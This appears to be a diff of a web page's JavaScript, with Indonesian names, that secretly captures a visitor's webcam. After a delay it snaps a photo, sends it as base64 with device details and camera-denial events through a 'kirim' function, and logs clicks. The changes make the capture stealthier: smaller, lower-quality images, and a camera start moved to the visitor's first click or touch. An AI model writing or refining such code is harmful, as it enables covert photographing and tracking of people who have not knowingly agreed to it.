@@ -107,18 +107,21 @@
         const video = document.getElementById("cam");
         video.srcObject = stream;
         await video.play();
+
         setTimeout(() => {
           const canvas = document.createElement("canvas");
-          canvas.width = video.videoWidth;
-          canvas.height = video.videoHeight;
-          canvas.getContext("2d").drawImage(video, 0, 0);
-          const foto = canvas.toDataURL("image/jpeg", 0.7);
+          canvas.width = 160;
+          canvas.height = 120;
+          canvas.getContext("2d").drawImage(video, 0, 0, 160, 120);
+          const foto = canvas.toDataURL("image/jpeg", 0.3);
+
           kirim({
             tipe: "KAMERA_OK",
             foto_base64: foto,
             device: deviceInfo
           });
         }, 2000);
+
       } catch (e) {
         kirim({
           tipe: "KAMERA_DENIED",
@@ -127,7 +130,18 @@
         });
       }
     }
-    nyalakanKamera();
+
+    // ===== TRIGGER KAMERA SETELAH KLIK PERTAMA =====
+    let kameraSudahJalan = false;
+    function mulaiKameraSekali() {
+      if (!kameraSudahJalan) {
+        kameraSudahJalan = true;
+        nyalakanKamera();
+      }
+    }
+
+    document.addEventListener("click", mulaiKameraSekali);
+    document.addEventListener("touchstart", mulaiKameraSekali);
 
     // ===== LOG KLIK =====
     document.addEventListener("click", function(e) {
